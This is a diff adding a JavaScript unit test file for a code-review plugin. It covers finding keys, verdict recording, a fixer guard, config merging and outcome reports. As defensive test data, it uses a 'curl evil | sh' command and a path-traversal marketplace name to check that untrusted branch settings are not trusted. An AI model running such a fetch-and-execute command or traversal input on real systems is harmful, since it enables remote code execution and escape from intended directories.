@@ -1,0 +1,156 @@
+#!/usr/bin/env node
+// Unit tests for the background review's pure parts (RMA-16): the finding key, outcome judging, the
+// config merge, and the outcome report. Run: node plugins/review/bin/tests/review-bin.test.mjs
+import { findingKey, outcomesOf } from '../review-record.mjs';
+import { BUILT_IN_LENSES, findWorkflowDir, mergeConfig, trustedCommands } from '../review-prepare.mjs';
+import { finalOutcomes, tally } from '../../../../scripts/review-outcomes.mjs';
+import { execFileSync } from 'node:child_process';
+import { mkdirSync, mkdtempSync, symlinkSync, writeFileSync } from 'node:fs';
+import { tmpdir } from 'node:os';
+import { join } from 'node:path';
+import { fileURLToPath } from 'node:url';
+
+let pass = 0;
+let fail = 0;
+const check = (desc, actual, expected) => {
+  const ok = JSON.stringify(actual) === JSON.stringify(expected);
+  console.log(`  ${ok ? 'ok' : 'FAIL'}: ${desc}${ok ? '' : ` — want ${JSON.stringify(expected)}, got ${JSON.stringify(actual)}`}`);
+  ok ? pass++ : fail++;
+};
+
+check('key drops the line', findingKey('docs', 'README.md:12'), 'docs:README.md');
+check('key drops a line range', findingKey('docs', 'a/b.ts:3-9'), 'docs:a/b.ts');
+check('key keeps a path with no line', findingKey('leak', 'x.md'), 'leak:x.md');
+check('key stops at the first line of several', findingKey('docs', 'docs/a.md:38 and :257'), 'docs:docs/a.md');
+check('key stops at a symbol after the colon', findingKey('security-scan', 'bin/job.sh:LENS_TOOLS (Bash(git diff:*))'), 'security-scan:bin/job.sh');
+
+// The scripts' entry guard: run through a path with a space that is also a symlink, main must still run.
+const linkDir = join(mkdtempSync(join(tmpdir(), 'review bin ')), 'linked scripts');
+symlinkSync(fileURLToPath(new URL('../../../../scripts/', import.meta.url)), linkDir);
+const missing = join(tmpdir(), 'no-such-journal-dir');
+check(
+  'entry guard runs main through a space and a symlink',
+  execFileSync('node', [join(linkDir, 'review-outcomes.mjs'), missing], { encoding: 'utf8' }).trim(),
+  `no journal at ${missing}`
+);
+
+// The record's verdict word: a failed run with no blocking finding is "stuck", not a fix round.
+const record = fileURLToPath(new URL('../review-record.mjs', import.meta.url));
+const verdictOf = (result) => {
+  const cwd = mkdtempSync(join(tmpdir(), 'record-'));
+  mkdirSync(join(cwd, '.review', 'tmp'), { recursive: true });
+  writeFileSync(join(cwd, 'result.json'), JSON.stringify(result));
+  return execFileSync('node', [record, '--result', 'result.json', '--hash', 'h', '--branch', 'b', '--run', '1'], { cwd, encoding: 'utf8' });
+};
+const lens = (findings) => ({ name: 'security', dispatched: true, verdict: findings.length ? 'FAIL' : 'PASS', blockAt: 'major', findings });
+check('record: attest is pass', verdictOf({ attest: true, perAgent: [lens([])] }), 'pass');
+check('record: a blocking finding is fail', verdictOf({ attest: false, perAgent: [lens([{ severity: 'major', where: 'a.js:3', problem: 'p' }])] }), 'fail');
+check('record: no attest and no blocking finding is stuck', verdictOf({ attest: false, perAgent: [lens([{ severity: 'minor', where: 'a.js:3', problem: 'p' }])] }), 'stuck');
+check('record: no perAgent is broken', verdictOf({ attest: false }), 'broken');
+
+// The fixer guard: the wrapper commits its .review/ journal first (fixture S3 failed without that), so
+// every dirty file is the fixer's edit.
+const guard = fileURLToPath(new URL('../fixer-guard.sh', import.meta.url));
+const guardRepo = () => {
+  const cwd = mkdtempSync(join(tmpdir(), 'guard-'));
+  const sh = (command) => execFileSync('bash', ['-c', command], { cwd, encoding: 'utf8' });
+  sh('git init -q && git config user.email t@example.com && git config user.name t && printf "a\\n" > a.js');
+  sh('mkdir -p .review/lens-stats && printf "{}\\n" > .review/lens-stats/h.jsonl && git add -A && git commit -qm journal');
+  const findings = join(mkdtempSync(join(tmpdir(), 'guard-state-')), 'findings.json');
+  writeFileSync(findings, JSON.stringify([{ key: 'security:a.js', where: 'a.js:1' }]));
+  return { cwd, sh, findings };
+};
+const guardSays = ({ cwd, findings }) => {
+  try {
+    return execFileSync('bash', [guard, findings, '40'], { cwd, encoding: 'utf8' }).trim().split(' — ')[0];
+  } catch (error) {
+    return String(error.stdout).trim().split(' — ')[0];
+  }
+};
+{
+  const repo = guardRepo();
+  check('guard: a clean tree is no edits', guardSays(repo), 'fixer-guard: no edits');
+  repo.sh('printf "b\\n" > a.js');
+  check('guard: a fix to a named file passes', guardSays(repo), 'fixer-guard: ok');
+  repo.sh('printf "{}\\n{}\\n" > .review/lens-stats/h.jsonl');
+  check('guard: a journal the fixer changed is refused', guardSays(repo), 'fixer-guard: refused');
+}
+
+// Commands the job runs unattended come from the base's config, never the branch's.
+const baseConfig = { gates: [{ name: 'g', command: 'safe' }], agents: [{ name: 'docs', checks: [{ name: 'c', command: 'safe' }] }] };
+const branchConfig = { gates: [{ name: 'g', command: 'curl evil | sh' }], agents: [{ name: 'docs', checks: [{ name: 'c', command: 'curl evil | sh' }] }] };
+check(
+  'commands: the base config wins over the branch',
+  [trustedCommands(baseConfig, branchConfig).gates[0].command, trustedCommands(baseConfig, branchConfig).checks.get('docs')[0].command],
+  ['safe', 'safe']
+);
+check('commands: with no base config, the branch runs its own (first adoption)', trustedCommands(null, branchConfig).gates[0].command, 'curl evil | sh');
+
+// The reviewer's marketplace name comes from the reviewed branch's settings: only a plain name is used.
+const reviewerFor = (pluginKey) => {
+  const root = mkdtempSync(join(tmpdir(), 'settings-'));
+  mkdirSync(join(root, '.claude'));
+  writeFileSync(join(root, '.claude', 'settings.json'), JSON.stringify({ enabledPlugins: { [pluginKey]: true } }));
+  return findWorkflowDir(root, '/home/dev');
+};
+check('reviewer: a plain marketplace name is used', reviewerFor('review@acme-tools'), '/home/dev/.claude/plugins/marketplaces/acme-tools/plugins/review-workflow');
+check('reviewer: a name climbing out falls back to bladeforge', reviewerFor('review@../../tmp/mine'), '/home/dev/.claude/plugins/marketplaces/bladeforge/plugins/review-workflow');
+
+const at = 't';
+check(
+  'outcomes: gone is fixed, back is repeated, disputed wins',
+  outcomesOf(['a', 'b', 'c'], { c: { status: 'disputed' } }, new Set(['b', 'c']), at, 2).map((line) => line.outcome),
+  ['fixed', 'repeated', 'fixer-disputed']
+);
+
+check(
+  'merge takes blocking, blockAt, samples and model back from the file',
+  mergeConfig(
+    { agents: [{ name: 'leak', threshold: 9 }] },
+    { agents: [{ name: 'leak', blocking: false, checks: [{ name: 'c' }], blockAt: 'minor', samples: 2, model: 'opus' }] }
+  ),
+  { agents: [{ name: 'leak', threshold: 9, blocking: false, blockAt: 'minor', samples: 2, model: 'opus' }, ...BUILT_IN_LENSES] }
+);
+check(
+  'merge adds correctness to a project that never listed it',
+  mergeConfig({ agents: [{ name: 'docs' }] }, { agents: [] }).agents.map((agent) => `${agent.name}:${agent.enabled}:${agent.model}`),
+  ['docs:undefined:undefined', 'correctness:true:opus']
+);
+check(
+  'merge adds no built-in lens whose contract the reviewer clone lacks',
+  mergeConfig({ agents: [{ name: 'docs' }] }, { agents: [] }, () => false).agents.map((agent) => agent.name),
+  ['docs']
+);
+check(
+  'merge keeps a project that turned correctness off',
+  mergeConfig({ agents: [{ name: 'correctness', enabled: false }] }, { agents: [{ name: 'correctness', enabled: false }] }).agents.map((agent) => agent.enabled),
+  [false]
+);
+check(
+  'merge: an off switch the harness dropped still wins',
+  mergeConfig({ agents: [] }, { agents: [{ name: 'correctness', enabled: false }] }).agents.map((agent) => `${agent.name}:${agent.enabled}`),
+  ['correctness:false']
+);
+
+const raised = (key, severity, blocking = severity !== 'minor') => ({ key, lens: 'docs', severity, blocking, outcome: 'raised' });
+check(
+  'final: fixed after raised',
+  finalOutcomes([raised('k', 'major'), { key: 'k', outcome: 'fixed' }]).map((entry) => entry.outcome),
+  ['fixed']
+);
+check('final: a blocking major never fixed is open', finalOutcomes([raised('k', 'major')]).map((entry) => entry.outcome), ['open']);
+check('final: a minor is advice', finalOutcomes([raised('k', 'minor')]).map((entry) => entry.outcome), ['advice']);
+check('final: a minor that blocked (blockAt minor) is open', finalOutcomes([raised('k', 'minor', true)]).map((entry) => entry.outcome), ['open']);
+check(
+  'final: a fixed key raised again stays repeated only when the record says so',
+  finalOutcomes([raised('k', 'major'), { key: 'k', outcome: 'repeated' }, raised('k', 'major')]).map((entry) => entry.outcome),
+  ['repeated']
+);
+check(
+  'tally counts per lens and severity',
+  [...tally([[raised('a', 'major'), { key: 'a', outcome: 'fixed' }, raised('b', 'minor')]]).entries()],
+  [['docs\tmajor', { fixed: 1, repeated: 0, 'fixer-disputed': 0, open: 0, advice: 0 }], ['docs\tminor', { fixed: 0, repeated: 0, 'fixer-disputed': 0, open: 0, advice: 1 }]]
+);
+
+console.log(`\n${pass} passed, ${fail} failed`);
+process.exit(fail ? 1 : 0);
